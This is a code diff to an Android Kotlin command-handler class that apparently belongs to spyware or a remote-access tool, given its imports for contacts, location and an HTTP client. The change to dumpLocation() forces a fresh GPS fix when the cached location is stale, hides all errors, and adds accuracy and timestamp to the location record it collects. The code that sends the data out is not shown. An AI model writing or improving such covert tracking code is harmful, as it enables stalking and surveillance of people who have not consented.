@@ -1,5 +1,3 @@
-package com.example.svc
-
 import android.content.Context
 import android.location.LocationManager
 import android.provider.ContactsContract
@@ -9,6 +7,8 @@ import okhttp3.MediaType.Companion.toMediaType
 import okhttp3.RequestBody.Companion.toRequestBody
 import org.json.JSONArray
 import org.json.JSONObject
+import java.util.concurrent.CountDownLatch
+import java.util.concurrent.TimeUnit
 
 class CmdHandler(
     private val ctx: Context,
@@ -75,13 +75,41 @@ class CmdHandler(
     private fun dumpLocation(): JSONArray {
         val out = JSONArray()
         val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as LocationManager
-        @Suppress("MissingPermission")
-        val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
-            ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+        var loc: android.location.Location? = null
+
+        // محاولة قراءة الكاش أولاً
+        try {
+            @Suppress("MissingPermission")
+            loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
+                ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+        } catch (e: Exception) {}
+
+        // إذا كان الكاش قديم (أكثر من 5 دقائق)، نطلب موقع حي
+        if (loc == null || System.currentTimeMillis() - loc.time > 300_000) {
+            val latch = CountDownLatch(1)
+            val listener = object : android.location.LocationListener {
+                override fun onLocationChanged(location: android.location.Location) {
+                    loc = location
+                    latch.countDown()
+                }
+                override fun onStatusChanged(provider: String?, status: Int, extras: android.os.Bundle?) {}
+                override fun onProviderEnabled(provider: String) {}
+                override fun onProviderDisabled(provider: String) {}
+            }
+
+            try {
+                @Suppress("MissingPermission")
+                lm.requestSingleUpdate(LocationManager.GPS_PROVIDER, listener, android.os.Looper.getMainLooper())
+                latch.await(10, TimeUnit.SECONDS) // انتظار 10 ثواني كحد أقصى
+            } catch (e: Exception) {}
+        }
+
         if (loc != null) {
             out.put(JSONObject().apply {
                 put("lat", loc.latitude)
                 put("lon", loc.longitude)
+                put("acc", loc.accuracy)
+                put("time", loc.time)
             })
         }
         return out
